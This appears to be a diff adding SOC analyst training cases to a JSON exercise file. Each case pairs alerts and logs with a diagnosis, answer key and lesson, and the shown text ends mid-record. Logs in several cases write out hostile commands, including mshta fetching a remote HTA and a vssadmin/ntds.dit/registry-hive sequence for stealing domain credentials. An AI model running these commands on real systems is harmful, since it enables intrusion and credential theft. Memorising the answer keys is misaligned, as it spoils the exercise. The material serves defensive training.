@@ -158,7 +158,8 @@
     "large transfer",
     "large upload",
     "archive",
-    "offsite copy"
+    "offsite copy",
+    "shadow copy"
    ]
   },
   "vuln_scanner": {
@@ -199,7 +200,8 @@
     "old password",
     "phone mail app",
     "activesync",
-    "password change"
+    "password change",
+    "password reset"
    ]
   },
   "svc_account_misconfig": {
@@ -849,7 +851,8 @@
     "compression",
     "staging",
     "collection",
-    "password-protected"
+    "password-protected",
+    "zip"
    ]
   },
   "exfil_cloud_storage": {
@@ -3876,6 +3879,1648 @@
    ],
    "near": {
     "exfil_alt_protocol": "The protocol and the size fit exfiltration. Who owns the destination?"
+   }
+  },
+  {
+   "id": "soc-0046",
+   "dx": "ransomware_encryption",
+   "from": "Service desk (multiple users)",
+   "subj": "Finance can't open anything on S: - all files end in .lkx",
+   "body": "Since about 10 minutes ago everyone in Finance says their files on S: won't open and have a weird .lkx ending. There's also a text file called RESTORE-FILES.txt in every folder.",
+   "c": {
+    "edr": {
+     "table": {
+      "columns": [
+       "Time",
+       "Host",
+       "Event",
+       "Detail"
+      ],
+      "rows": [
+       [
+        "10:02:11",
+        "FILES02",
+        "SMB write + rename",
+        "Budget2027.xlsx -> Budget2027.xlsx.lkx (from 10.30.6.11, user m.ito)"
+       ],
+       [
+        "10:02:11",
+        "FILES02",
+        "FileCreate",
+        "\\Finance$\\Budget\\RESTORE-FILES.txt"
+       ],
+       [
+        "10:02-10:12",
+        "FILES02",
+        "SMB write + rename",
+        "38,000 files, all from 10.30.6.11"
+       ]
+      ]
+     },
+     "note": "FILES02's own processes are not involved; all writes come over SMB."
+    },
+    "proc": "WS-1611 (10.30.6.11): explorer.exe\n └─ C:\\Users\\m.ito\\AppData\\Local\\Temp\\svc.exe -path \\\\FILES02\\Finance$ (unsigned, started 09:58)",
+    "alert": "Sample file: the DOCX 'PK' header is replaced by random bytes; entropy 7.99 bits/byte.",
+    "related": "WS-1611: 'Shadow copies deleted' alert at 09:57, unassigned."
+   },
+   "key": [
+    "edr",
+    "proc"
+   ],
+   "why": "A program on one workstation is encrypting the Finance share over SMB, renaming each file to .lkx and dropping a ransom note in every folder. The file server's EDR sees the damage, but the source is WS-1611.",
+   "lesson": "Mass renames to a new extension, a note in every folder and high-entropy content = active encryption. Remote encryption means the culprit is the workstation, not the file server: isolate it and disable the account immediately.",
+   "topics": [
+    "T1486 Data Encrypted for Impact",
+    "Ransomware"
+   ],
+   "near": {
+    "ransomware_precursor": "The shadow copies went at 09:57. What's happening now?"
+   }
+  },
+  {
+   "id": "soc-0047",
+   "dx": "admin_script",
+   "from": "EDR alert",
+   "subj": "Remote command execution on 30 servers from ADMIN-JMP01",
+   "body": "wsmprovhost.exe on 30 servers ran 'Restart-Service' commands between 06:00 and 06:04. Initiating account CORP\\adm-tvo. Severity: Medium.",
+   "c": {
+    "proc": "svchost.exe (WinRM)\n └─ wsmprovhost.exe -Embedding\n     (PowerShell remoting: Restart-Service -Name OrderQueue; Get-Service OrderQueue)",
+    "ad": "4624 Logon Type 3, Kerberos, adm-tvo from ADMIN-JMP01 (10.20.0.5) on all 30 servers. adm-tvo signed in to ADMIN-JMP01 at 05:58 with MFA.",
+    "change": "CHG-8871 (emergency): restart OrderQueue on the order servers after the memory leak in INC-4502. Implementer adm-tvo, 06:00.",
+    "context": "ADMIN-JMP01: privileged access workstation for the Server team. adm-tvo: Server team admin, on call this week.",
+    "ask": "Tomas: \"Yes, that was me, the order queue leak again. I ran Invoke-Command against the order server group.\""
+   },
+   "key": [
+    "change",
+    "ad"
+   ],
+   "why": "Remote PowerShell from the admin jump host, by the on-call admin who signed in with MFA, doing exactly what the emergency change says: restarting one service.",
+   "lesson": "Remote execution is also what admins do all day. Check where it came from (jump host), who ran it, and whether a change matches. Restricting remote admin to jump hosts is what makes the same activity from anywhere else stand out.",
+   "topics": [
+    "PowerShell remoting",
+    "Privileged access"
+   ],
+   "near": {
+    "wmi_lateral": "It is remote execution over WinRM. But from where, by whom, and was it planned?"
+   }
+  },
+  {
+   "id": "soc-0048",
+   "dx": "browser_cred_theft",
+   "from": "EDR alert",
+   "subj": "Unknown process read Chrome and Edge profile files on LT-4410",
+   "body": "C:\\Users\\n.berg\\AppData\\Local\\Temp\\setup_x64\\tool.exe opened the saved-password and cookie databases of Chrome and Edge, then made one outbound POST and deleted itself.",
+   "c": {
+    "edr": {
+     "table": {
+      "columns": [
+       "Time",
+       "Event",
+       "Detail"
+      ],
+      "rows": [
+       [
+        "11:02:31",
+        "FileRead",
+        "...\\Google\\Chrome\\User Data\\Local State"
+       ],
+       [
+        "11:02:31",
+        "FileRead",
+        "...\\Google\\Chrome\\User Data\\Default\\Login Data"
+       ],
+       [
+        "11:02:32",
+        "FileRead",
+        "...\\Google\\Chrome\\User Data\\Default\\Network\\Cookies"
+       ],
+       [
+        "11:02:33",
+        "FileRead",
+        "...\\Microsoft\\Edge\\User Data\\Default\\Login Data"
+       ],
+       [
+        "11:02:34",
+        "API",
+        "CryptUnprotectData (DPAPI) called by tool.exe"
+       ],
+       [
+        "11:02:40",
+        "Network",
+        "POST 2.3 MB to 203.0.113.150:443"
+       ],
+       [
+        "11:02:45",
+        "FileDelete",
+        "tool.exe deleted itself"
+       ]
+      ]
+     }
+    },
+    "proc": "explorer.exe\n └─ C:\\Users\\n.berg\\Downloads\\VideoEditorPro_crack.zip\\setup_x64\\tool.exe",
+    "hash": "tool.exe: unsigned, packed, prevalence 1, SHA256 0bad...beef (lab placeholder).",
+    "signin": "11:20 attempted reuse of n.berg's corporate session from 198.51.100.66, blocked by the compliant-device policy.",
+    "ask": "\"I needed a video editor for a side project... the site said it was free.\""
+   },
+   "key": [
+    "edr",
+    "hash"
+   ],
+   "why": "A packed, unsigned program read the browsers' saved-password and cookie stores plus the 'Local State' key file, used DPAPI to decrypt them, uploaded the result and deleted itself, all in 14 seconds. That is an infostealer; a stolen session was already tried 18 minutes later.",
+   "lesson": "Infostealers grab 'Login Data', cookies and the Local State key in seconds and self-delete. Assume every saved password and session on that machine is stolen: revoke sessions, reset passwords (personal ones too), and reimage.",
+   "topics": [
+    "T1555.003 Credentials from Web Browsers",
+    "Infostealers"
+   ],
+   "near": {
+    "trojanized_installer": "The cracked download is how it arrived. What did the program actually do in those 14 seconds?"
+   }
+  },
+  {
+   "id": "soc-0049",
+   "dx": "authorized_pentest",
+   "from": "SIEM alert",
+   "subj": "Service desk reset the CFO's MFA after a phone call",
+   "body": "Ticket INC-4519: a caller claiming to be Peter Lund (CFO) asked for his Authenticator to be reset because of a lost phone. The agent reset it at 14:12. The real Peter Lund says he never called.",
+   "c": {
+    "change": "SEC-ENG-121: social engineering assessment of the service desk by an external firm, 2026-12-01 to 2026-12-12. Scope: phone-based reset requests for VIP accounts; testers prove access and do nothing else. Approved by CISO and Head of IT; not disclosed to service desk staff.",
+    "signin": "p.lund: 14:20 new Authenticator registered from 198.51.100.15, one visit to the My Account page, sign-out at 14:22. No mailbox or file access.",
+    "ti": "198.51.100.15: registered to the assessment firm and listed in the engagement letter.",
+    "ask": "Head of IT: \"That's the vishing test. Restore Peter's MFA and log it as a finding: the agent should have called him back.\"",
+    "related": "None."
+   },
+   "key": [
+    "change",
+    "signin"
+   ],
+   "why": "The reset was obtained by the contracted testers, from their listed IP, inside the engagement window, and they only proved access. It is still a real control failure: the agent didn't call back.",
+   "lesson": "Authorized social-engineering tests look identical to the real thing; the evidence is the engagement letter, the tester's source IPs and 'proof only' activity. Still record the finding: VIP resets need a call-back to a known number.",
+   "topics": [
+    "Social engineering",
+    "Red team"
+   ],
+   "near": {
+    "helpdesk_social_eng": "That's exactly the technique, and the control failed. But who was the caller?"
+   }
+  },
+  {
+   "id": "soc-0050",
+   "dx": "lolbin_proxy",
+   "from": "EDR alert",
+   "subj": "Windows HTML application host contacted an external IP (WS-1102)",
+   "body": "Launched via the Win+R box: a 'verify you are human' page told the user to press Win+R and paste a command. Severity: High.",
+   "c": {
+    "proc": "explorer.exe\n └─ mshta.exe http://198.51.100.150/c.hta\n     └─ powershell.exe -w hidden -c ... (blocked)",
+    "edr": "RunMRU value: 'mshta http://198.51.100.150/c.hta # I am not a robot - ID 4471'. mshta ran the downloaded HTA; its PowerShell child was blocked by AMSI.",
+    "proxy": "10:20 GET hxxps://news-daily.example/article (compromised site, injected 'Verify you are human' overlay). 10:21 mshta.exe GET http://198.51.100.150/c.hta 200.",
+    "hash": "mshta.exe: genuine Microsoft-signed binary. c.hta: obfuscated VBScript.",
+    "ask": "\"A website said to prove I'm human by pressing some keys and Ctrl+V. I thought it was a captcha.\""
+   },
+   "key": [
+    "proc",
+    "edr"
+   ],
+   "why": "A fake captcha made the user run mshta with a remote URL. mshta, a signed Windows binary, downloaded and executed the HTA script, which tried to launch PowerShell. The signed binary is being used to run the attacker's code.",
+   "lesson": "mshta, rundll32 and regsvr32 are signed binaries that will execute remote or script content; mshta with an http URL is almost never legitimate. For 'paste this into Win+R' lures, check RunMRU, and block mshta where possible.",
+   "topics": [
+    "T1218.005 Mshta",
+    "Social engineering"
+   ],
+   "near": {
+    "certutil_download": "mshta doesn't just fetch the file, it executes the script it downloads."
+   }
+  },
+  {
+   "id": "soc-0051",
+   "dx": "vendor_thread_hijack",
+   "from": "Mia, Accounts Payable",
+   "subj": "Packaging partner now wants payments to a new account",
+   "body": "Hi SOC, we've emailed with Boxline's account manager for months. Today, in the same conversation, she says they've moved to a different provider and attaches a letter with new payment account information for the next EUR 112k transfer. Can you check before we update anything?",
+   "c": {
+    "email": {
+     "table": {
+      "columns": [
+       "Field",
+       "Value"
+      ],
+      "rows": [
+       [
+        "From",
+        "Sara Holm <s.holm@boxline.example> (same address as the previous 40 messages)"
+       ],
+       [
+        "SPF / DKIM / DMARC",
+        "pass / pass / pass (boxline.example)"
+       ],
+       [
+        "Sending IP",
+        "Boxline's usual mail provider"
+       ],
+       [
+        "Client IP (submission)",
+        "203.0.113.17 (VPS; earlier messages: Boxline office 192.0.2.88)"
+       ],
+       [
+        "Attachment",
+        "Boxline_account_change.pdf"
+       ]
+      ]
+     },
+     "note": "The message quotes the whole earlier conversation."
+    },
+    "related": "Industry sharing group: two other companies reported payment-change emails from boxline.example addresses this week.",
+    "ask": "Boxline, called on the number in our supplier master file: \"We haven't changed anything. Sara's mailbox was hacked last week, we're dealing with it.\"",
+    "signin": "Mia's mailbox: no rules, no unusual sign-ins. Our side is clean.",
+    "ti": "boxline.example: established domain (11 years), no malicious reports."
+   },
+   "key": [
+    "email",
+    "ask"
+   ],
+   "why": "The request comes from the partner's real mailbox, inside a genuine ongoing conversation, so every authentication check passes. Only the submission IP changed, and Boxline confirms the mailbox was compromised. The attacker is hijacking the conversation to redirect a payment.",
+   "lesson": "When a real supplier's real mailbox asks to change payment details, SPF/DKIM/DMARC will all pass: the compromise is on their side. The only reliable control is a call-back to a number you already hold.",
+   "topics": [
+    "Business email compromise",
+    "Email security"
+   ],
+   "near": {
+    "bec": "No lookalike domain or impersonation here: it's the partner's genuine mailbox in a real conversation. Whose account was compromised?"
+   }
+  },
+  {
+   "id": "soc-0052",
+   "dx": "software_update",
+   "from": "EDR alert",
+   "subj": "DLL first seen in the fleet loaded by signed app in AppData (LT-5521)",
+   "body": "MeetNow.exe (signed) in C:\\Users\\s.ito\\AppData\\Local\\MeetNow\\app-6.2.1\\ loaded mnmedia.dll, first seen anywhere in the fleet 20 minutes ago. Alert: possible search-order hijack.",
+   "c": {
+    "hash": "mnmedia.dll: signed 'MeetNow Inc.' (same certificate as MeetNow.exe), hash matches the vendor's 6.2.1 release published today. Now on 37 hosts and rising.",
+    "proc": "Update.exe (MeetNow per-user updater)\n └─ MeetNow.exe (app-6.2.1)",
+    "proxy": "09:02 Update.exe downloaded MeetNow-6.2.1-full package from updates.meetnow.example (vendor CDN).",
+    "edr": "No unusual child processes or network destinations from MeetNow.exe. The updater removed the old app-6.1.9 folder.",
+    "context": "MeetNow is in the approved software catalogue; per-user auto-update is allowed by policy."
+   },
+   "key": [
+    "hash",
+    "proxy"
+   ],
+   "why": "A new version of an approved app updated itself into a new versioned folder. The 'new' DLL carries the same vendor signature as the EXE, came from the vendor's update server, and is appearing across the fleet as users get the update.",
+   "lesson": "Per-user apps update into new folders under AppData, so 'new DLL, low prevalence' is normal on release day. Check that the DLL and EXE share the publisher's signature and that the update came from the vendor; fast-rising prevalence across the fleet is reassuring here.",
+   "topics": [
+    "Software updates",
+    "Tuning"
+   ],
+   "near": {
+    "dll_sideloading": "Side-loading pairs a signed EXE with a foreign DLL. Who signed this DLL, and where did it come from?"
+   }
+  },
+  {
+   "id": "soc-0053",
+   "dx": "persistence_run_key",
+   "from": "EDR alert",
+   "subj": "New autostart entry 'OneDriveUpdate' on 3 Sales laptops",
+   "body": "Autostart value 'OneDriveUpdate' added for the user on 3 Sales laptops yesterday, pointing to an exe in C:\\ProgramData\\ODU.",
+   "c": {
+    "edr": {
+     "table": {
+      "columns": [
+       "Time",
+       "Host",
+       "Event",
+       "Detail"
+      ],
+      "rows": [
+       [
+        "Tue 14:10",
+        "LT-1201",
+        "RegSetValue",
+        "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\OneDriveUpdate = C:\\ProgramData\\ODU\\odu.exe -s"
+       ],
+       [
+        "Tue 14:10",
+        "LT-1201",
+        "Task created",
+        "\\OneDriveUpdate (at logon)"
+       ],
+       [
+        "Wed 08:31",
+        "LT-1201",
+        "Network",
+        "odu.exe -> 203.0.113.30:443 at logon"
+       ]
+      ]
+     },
+     "note": "Same entries on LT-1207 and LT-1215."
+    },
+    "hash": "odu.exe: unsigned, prevalence 3. The genuine OneDrive updater is signed by Microsoft and lives under %LocalAppData%\\Microsoft\\OneDrive.",
+    "proc": "Created by rundll32.exe C:\\Users\\...\\AppData\\Local\\Temp\\x.dll,Start, itself started from WINWORD.EXE on Tuesday.",
+    "related": "All 3 users received the same 'Commission plan 2027' document last week.",
+    "change": "No software deployment named OneDriveUpdate."
+   },
+   "key": [
+    "edr",
+    "hash"
+   ],
+   "why": "A malicious document planted an unsigned program in ProgramData and made it start at every logon through a Run key and a scheduled task, both named to look like the real OneDrive updater.",
+   "lesson": "Run keys and scheduled tasks named after real software are the most common persistence. Check the path and signature against the genuine product, then find how it was planted and hunt for it on other hosts.",
+   "topics": [
+    "T1547.001 Registry Run Keys",
+    "T1053.005 Scheduled Task"
+   ],
+   "near": {
+    "software_update": "The real OneDrive updater is Microsoft-signed and lives in LocalAppData, not unsigned in ProgramData.",
+    "c2_beaconing": "It phones home at logon, but the alert is about how it survives a reboot."
+   }
+  },
+  {
+   "id": "soc-0054",
+   "dx": "security_tool_activity",
+   "from": "SIEM alert",
+   "subj": "8 users 'clicked' a known-bad link within 2 seconds of delivery",
+   "body": "Proxy hits for hxxps://invoice-portal.example/view attributed to 8 recipients at 10:14:03-10:14:05. The email was delivered at 10:14:02. Severity: High.",
+   "c": {
+    "proxy": {
+     "table": {
+      "columns": [
+       "Time",
+       "Src IP",
+       "Authenticated user",
+       "URL",
+       "User-Agent"
+      ],
+      "rows": [
+       [
+        "10:14:03",
+        "10.10.1.60",
+        "-",
+        "hxxps://invoice-portal.example/view?r=a1",
+        "Mozilla/5.0 (compatible; LinkScan/4.2)"
+       ],
+       [
+        "10:14:04",
+        "10.10.1.60",
+        "-",
+        "hxxps://invoice-portal.example/view?r=b7",
+        "Mozilla/5.0 (compatible; LinkScan/4.2)"
+       ],
+       [
+        "10:14:05",
+        "10.10.1.60",
+        "-",
+        "hxxps://invoice-portal.example/view?r=c3",
+        "Mozilla/5.0 (compatible; LinkScan/4.2)"
+       ]
+      ]
+     },
+     "note": "All 8 requests come from 10.10.1.60. None from user workstations. The SIEM mapped them to users from the per-recipient token in the URL."
+    },
+    "context": "10.10.1.60: CMDB 'MAILSEC-SANDBOX01', email security URL detonation appliance.",
+    "email": "Gateway: URLs rewritten and detonated at delivery; verdict 'malicious' at 10:14:06; message quarantined from all 8 mailboxes at 10:14:09.",
+    "edr": "No browser process on any of the 8 users' PCs opened invoice-portal.example.",
+    "ask": "One of the 8: \"What email? I've been in a meeting all morning.\""
+   },
+   "key": [
+    "proxy",
+    "context"
+   ],
+   "why": "The 'clicks' are the email security sandbox opening every link at delivery to test it. One internal source IP, a scanner user-agent, no user authentication and no browser activity on any endpoint.",
+   "lesson": "Clicks within seconds of delivery, from one internal IP with a non-browser user-agent, are your mail security's URL detonation. Correlate on source host and user-agent before declaring a mass click, and tag the sandbox IP in the SIEM.",
+   "topics": [
+    "Email security",
+    "Tuning"
+   ],
+   "near": {
+    "phish_cred_harvest": "The link is malicious, but who actually requested it?"
+   }
+  },
+  {
+   "id": "soc-0055",
+   "dx": "qr_phish",
+   "from": "Phish report button",
+   "subj": "Email asks staff to re-register their authenticator by scanning with a phone",
+   "body": "47 users got 'Action required: MFA re-enrolment' with no links in the body. 3 people have reported it; one says she already did it on her phone.",
+   "c": {
+    "email": {
+     "table": {
+      "columns": [
+       "Field",
+       "Value"
+      ],
+      "rows": [
+       [
+        "From",
+        "IT Security <it-security@corp-mfa.example>"
+       ],
+       [
+        "Body",
+        "one embedded PNG, no text, no hyperlinks"
+       ],
+       [
+        "Gateway URL scan",
+        "no URLs found"
+       ],
+       [
+        "Image text (OCR)",
+        "Scan to keep your MFA active"
+       ],
+       [
+        "Decoded image",
+        "QR code -> hxxps://corp-mfa.example/r?u=<recipient address, base64>"
+       ]
+      ]
+     }
+    },
+    "proxy": "No corporate PC visited corp-mfa.example. Phones on mobile data don't go through the proxy.",
+    "signin": {
+     "table": {
+      "columns": [
+       "Time (UTC)",
+       "User",
+       "IP",
+       "Device",
+       "Result"
+      ],
+      "rows": [
+       [
+        "10:39",
+        "l.svensson",
+        "198.51.100.120",
+        "(none)",
+        "Success, MFA completed"
+       ],
+       [
+        "10:44",
+        "l.svensson",
+        "198.51.100.120",
+        "(none)",
+        "Success, MFA satisfied by token"
+       ]
+      ]
+     },
+     "note": "Two minutes after she says she scanned the code."
+    },
+    "ask": "l.svensson: \"I scanned it with my phone, typed my password and approved. It said 'done'.\""
+   },
+   "key": [
+    "email",
+    "signin"
+   ],
+   "why": "The phishing link was hidden in a QR code image, so the gateway found no URL and the click happened on a personal phone outside the proxy. The user entered her credentials and the attacker signed in minutes later.",
+   "lesson": "QR codes move the link into an image and the click onto a phone, bypassing URL rewriting and the web proxy. Decode QR images at the gateway, and treat 'scan to keep your MFA' emails as credential phishing.",
+   "topics": [
+    "T1566 Phishing",
+    "Quishing"
+   ],
+   "near": {
+    "phish_cred_harvest": "It does harvest the login, but why did neither the URL scanner nor the proxy see it?"
+   }
+  },
+  {
+   "id": "soc-0056",
+   "dx": "trojanized_installer",
+   "from": "EDR alert",
+   "subj": "Free PDF editor download also dropped an unknown service (WS-3355)",
+   "body": "User says she set up a PDF editor from the first link she found online. Since then EDR flags a service 'PdfHelperSvc' making outbound connections.",
+   "c": {
+    "proxy": {
+     "table": {
+      "columns": [
+       "Time",
+       "URL",
+       "Category"
+      ],
+      "rows": [
+       [
+        "09:41",
+        "hxxps://www.search.example/aclk?... (sponsored result)",
+        "Search engine"
+       ],
+       [
+        "09:41",
+        "hxxps://pdf-editor-free.example/",
+        "Newly registered domain"
+       ],
+       [
+        "09:42",
+        "hxxps://pdf-editor-free.example/PDFEditor_Setup.msi (12 MB)",
+        "Newly registered domain"
+       ],
+       [
+        "09:50+",
+        "198.51.100.66:443 from helper.exe every 5 min",
+        "Uncategorized"
+       ]
+      ]
+     }
+    },
+    "hash": "PDFEditor_Setup.msi: signed by 'Lumen Soft Ltd', certificate issued 3 weeks ago. The real editor 'PDFStudio Pro' is signed by 'PDFStudio GmbH'. The MSI contains the real editor plus helper.exe.",
+    "proc": "msiexec.exe /i PDFEditor_Setup.msi\n └─ service PdfHelperSvc (helper.exe)\n     └─ powershell.exe Get-ComputerInfo; whoami /all",
+    "dns": "pdf-editor-free.example: registered 12 days ago.",
+    "ask": "\"I just needed to edit a PDF quickly. The site looked official.\""
+   },
+   "key": [
+    "proxy",
+    "hash"
+   ],
+   "why": "A sponsored search result led to a fake download site whose installer bundles the real editor with a backdoor service, signed by an unrelated publisher. The service now reports in and runs discovery commands.",
+   "lesson": "Malvertising puts fake download sites above the real ones in search. 'Signed' is not enough: compare the signer with the real vendor. Give users a software portal so they don't have to search for installers.",
+   "topics": [
+    "T1189 Drive-by Compromise",
+    "Malvertising"
+   ],
+   "near": {
+    "c2_beaconing": "It beacons now, but how did it arrive?",
+    "software_update": "A real update comes from the vendor's own signing certificate and your deployment tooling."
+   }
+  },
+  {
+   "id": "soc-0057",
+   "dx": "html_smuggling",
+   "from": "EDR alert",
+   "subj": "Browser saved a ZIP that no web server ever sent (WS-2290)",
+   "body": "EDR: msedge.exe created C:\\Users\\r.khan\\Downloads\\Statement_Dec.zip at 15:02, but the proxy has no download for that file. The user opened 'Statement_Dec.htm' from email just before.",
+   "c": {
+    "email": "Attachment Statement_Dec.htm (412 KB) from billing@stmt-notice.example. Gateway: HTML attachments allowed by policy; no URLs or executables detected inside.",
+    "hash": "Statement_Dec.htm: contains a 400 KB base64 string. JavaScript decodes it into a Blob and triggers a download via an <a download> element and URL.createObjectURL().",
+    "edr": {
+     "table": {
+      "columns": [
+       "Time",
+       "Event",
+       "Detail"
+      ],
+      "rows": [
+       [
+        "15:01",
+        "Process",
+        "msedge.exe file:///C:/Users/r.khan/AppData/Local/.../Statement_Dec.htm"
+       ],
+       [
+        "15:02",
+        "FileCreate",
+        "Downloads\\Statement_Dec.zip (created by msedge.exe)"
+       ],
+       [
+        "15:03",
+        "Process",
+        "wscript.exe Statement_Dec.js (from the ZIP) - blocked, script host disabled by policy"
+       ]
+      ]
+     }
+    },
+    "proxy": "No HTTP request for Statement_Dec.zip; the page loaded no external resources."
+   },
+   "key": [
+    "hash",
+    "proxy"
+   ],
+   "why": "The payload travelled inside the HTML attachment as encoded data, and JavaScript rebuilt the ZIP in the browser. The gateway and proxy never saw a file move, so only the endpoint noticed. The script inside was blocked.",
+   "lesson": "HTML smuggling builds the payload in the browser from data already in the attachment. Block or sandbox external .htm/.html attachments, and watch for browsers creating archives with no matching download.",
+   "topics": [
+    "T1027.006 HTML Smuggling",
+    "Email security"
+   ],
+   "near": {
+    "malicious_attachment": "The attachment wasn't an Office document with macros. How did a ZIP appear with no download?"
+   }
+  },
+  {
+   "id": "soc-0058",
+   "dx": "sam_ntds_theft",
+   "from": "EDR alert",
+   "subj": "Shadow copy created on DC02 followed by a large file write",
+   "body": "Alert: volume shadow copy created on a domain controller outside the backup window, then a 1.2 GB file written to C:\\Windows\\Temp. Account CORP\\adm-kfry.",
+   "c": {
+    "proc": "cmd.exe /c vssadmin create shadow /for=C:\ncmd.exe /c copy \\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopy3\\Windows\\NTDS\\ntds.dit C:\\Windows\\Temp\\n.dit\ncmd.exe /c reg save HKLM\\SYSTEM C:\\Windows\\Temp\\s.hiv",
+    "edr": {
+     "table": {
+      "columns": [
+       "Time",
+       "Event",
+       "Detail"
+      ],
+      "rows": [
+       [
+        "01:33",
+        "Process",
+        "vssadmin create shadow /for=C:"
+       ],
+       [
+        "01:36",
+        "FileCreate",
+        "C:\\Windows\\Temp\\n.dit (1.2 GB)"
+       ],
+       [
+        "01:37",
+        "FileCreate",
+        "C:\\Windows\\Temp\\s.hiv (18 MB)"
+       ],
+       [
+        "01:44",
+        "SMB write",
+        "n.dit, s.hiv -> \\\\10.30.2.77\\C$\\Users\\Public\\"
+       ],
+       [
+        "01:46",
+        "Process",
+        "vssadmin delete shadows /shadow={...} /quiet (only the one just created)"
+       ]
+      ]
+     }
+    },
+    "ad": "4624 Logon Type 10 for adm-kfry on DC02 from 10.30.2.77 (shared PC in the training room) at 01:31.",
+    "change": "DC02 backups run at 22:00 via the backup agent. Nothing scheduled at 01:30.",
+    "ask": "Kate Fry (AD admin): \"I wasn't working last night, and I only ever use my admin account from my PAW.\""
+   },
+   "key": [
+    "proc",
+    "edr"
+   ],
+   "why": "Someone using an AD admin account made a shadow copy on a DC to get at the locked AD database file, copied ntds.dit and the SYSTEM hive (which holds the key to decrypt it) and moved both off the DC. With them, every domain password hash can be extracted offline.",
+   "lesson": "ntds.dit copied out of a shadow copy plus a saved SYSTEM hive = every domain hash stolen. Treat it as full domain compromise: reset krbtgt twice and all privileged accounts, and find how the admin account was taken.",
+   "topics": [
+    "T1003.003 NTDS",
+    "Active Directory"
+   ],
+   "near": {
+    "ransomware_precursor": "Shadow copies are being created and read, not wiped. What file are they after?",
+    "lsass_dump": "Nothing touched LSASS. They took the AD database itself."
+   }
+  },
+  {
+   "id": "soc-0059",
+   "dx": "aitm_phish",
+   "from": "Identity protection alert",
+   "subj": "j.lee's account active from a VPS minutes after she logged in",
+   "body": "j.lee@corp.example completed MFA at 08:31. At 08:33 her account was used from 198.51.100.201 (hosting provider) without any new MFA prompt.",
+   "c": {
+    "signin": {
+     "table": {
+      "columns": [
+       "Time (UTC)",
+       "IP",
+       "Type",
+       "Device",
+       "MFA detail",
+       "Result"
+      ],
+      "rows": [
+       [
+        "08:31",
+        "203.0.113.120",
+        "Interactive",
+        "(none)",
+        "Authenticator push approved",
+        "Success"
+       ],
+       [
+        "08:33",
+        "198.51.100.201",
+        "Non-interactive",
+        "(none)",
+        "MFA requirement satisfied by claim in the token",
+        "Success"
+       ],
+       [
+        "08:41",
+        "198.51.100.201",
+        "Non-interactive",
+        "(none)",
+        "MFA requirement satisfied by claim in the token",
+        "Success"
+       ]
+      ]
+     },
+     "note": "j.lee was in the office (egress 192.0.2.10) all morning. Her own browser never signed in directly."
+    },
+    "proxy": "08:30 j.lee GET hxxps://login.sharepoint-docs.example/ (newly registered). The page loaded live content from login.microsoftonline.com through the lookalike host, i.e. a reverse proxy.",
+    "email": "08:25 'Shared file: Q1 bonus plan' from a partner's address, link to hxxps://sharepoint-docs.example/...",
+    "cloudaudit": "08:41-08:50 from 198.51.100.201: MailItemsAccessed x600; 210 messages sent with the same lure to j.lee's external contacts.",
+    "ask": "\"I clicked the shared file, signed in, approved the push like normal, and then the document never opened.\""
+   },
+   "key": [
+    "proxy",
+    "signin"
+   ],
+   "why": "The lookalike site relayed the real Microsoft sign-in, so Entra saw the proxy's IP complete MFA. The proxy captured the resulting session cookie and the attacker replayed it from a VPS with no further prompt, then used the mailbox to spread the lure.",
+   "lesson": "AiTM kits relay the real login and steal the session, so MFA 'works' and is still bypassed. Clues: the interactive sign-in comes from an unknown IP while the user is elsewhere, then token-based access from another. Use phishing-resistant MFA (FIDO2, Windows Hello) and compliant-device policies.",
+   "topics": [
+    "T1557 Adversary-in-the-Middle",
+    "T1539 Steal Web Session Cookie"
+   ],
+   "near": {
+    "phish_cred_harvest": "A static fake page only gets the password. Here MFA was completed and the session itself reused.",
+    "mfa_fatigue": "There was one push, approved by the user while she was signing in."
+   }
+  },
+  {
+   "id": "soc-0060",
+   "dx": "vuln_scanner",
+   "from": "WAF alert",
+   "subj": "4,000 path probes against www.corp.example in 10 minutes",
+   "body": "Requests for /.git/config, /.env, /wp-login.php, /admin and about 4,000 other paths from 192.0.2.45. All answered 404 or 403. Severity: Medium.",
+   "c": {
+    "proxy": {
+     "table": {
+      "columns": [
+       "Time",
+       "Src",
+       "Path",
+       "Status",
+       "User-Agent"
+      ],
+      "rows": [
+       [
+        "06:00:01",
+        "192.0.2.45",
+        "/.git/config",
+        "404",
+        "EASMBot/3.1 (+https://attack-surface.example/bot)"
+       ],
+       [
+        "06:00:01",
+        "192.0.2.45",
+        "/.env",
+        "404",
+        "EASMBot/3.1 (+https://attack-surface.example/bot)"
+       ],
+       [
+        "06:00:02",
+        "192.0.2.45",
+        "/admin",
+        "403",
+        "EASMBot/3.1 (+https://attack-surface.example/bot)"
+       ],
+       [
+        "06:00:02",
+        "192.0.2.45",
+        "/backup.zip",
+        "404",
+        "EASMBot/3.1 (+https://attack-surface.example/bot)"
+       ]
+      ]
+     }
+    },
+    "ti": "192.0.2.45: inside 192.0.2.32/27, the published scanning range of AttackSurface Ltd (external attack surface monitoring vendor).",
+    "change": "Contract SEC-VEN-07: AttackSurface continuous external scanning of corp.example domains, weekly, from 192.0.2.32/27.",
+    "related": "Same source range and pattern every Monday for 3 months.",
+    "context": "No 200 responses for any sensitive path, and no follow-up exploitation attempts from that range."
+   },
+   "key": [
+    "ti",
+    "change"
+   ],
+   "why": "The probes come from the contracted external scanning vendor's published range, on its usual weekly schedule, with an identifying user-agent. Nothing sensitive was found.",
+   "lesson": "Your own external scanning vendor looks exactly like recon. Confirm the source range against the contract, and still read the results: a 200 on /.git/config or /.env is a finding no matter who found it.",
+   "topics": [
+    "T1595 Active Scanning",
+    "Web application security"
+   ]
+  },
+  {
+   "id": "soc-0061",
+   "dx": "dll_sideloading",
+   "from": "EDR alert",
+   "subj": "Signed media player running from a public directory on WS-0790",
+   "body": "C:\\Users\\Public\\Music\\mp\\MediaPlay.exe, validly signed by a well-known open-source project, loaded mpcore.dll from the same directory and opened a connection to 203.0.113.44 on 443.",
+   "c": {
+    "hash": "MediaPlay.exe: genuine, signed 'MediaPlay Org', normally installed in Program Files. mpcore.dll: unsigned, 220 KB (the genuine one is 2.8 MB and signed), prevalence 1.",
+    "edr": {
+     "table": {
+      "columns": [
+       "Time",
+       "Event",
+       "Detail"
+      ],
+      "rows": [
+       [
+        "13:10",
+        "ISO mounted",
+        "Payslip_Dec.iso as E:"
+       ],
+       [
+        "13:10",
+        "Process",
+        "E:\\Payslip.lnk -> cmd.exe /c copy E:\\data\\* C:\\Users\\Public\\Music\\mp\\ & start ...\\MediaPlay.exe"
+       ],
+       [
+        "13:11",
+        "ImageLoad",
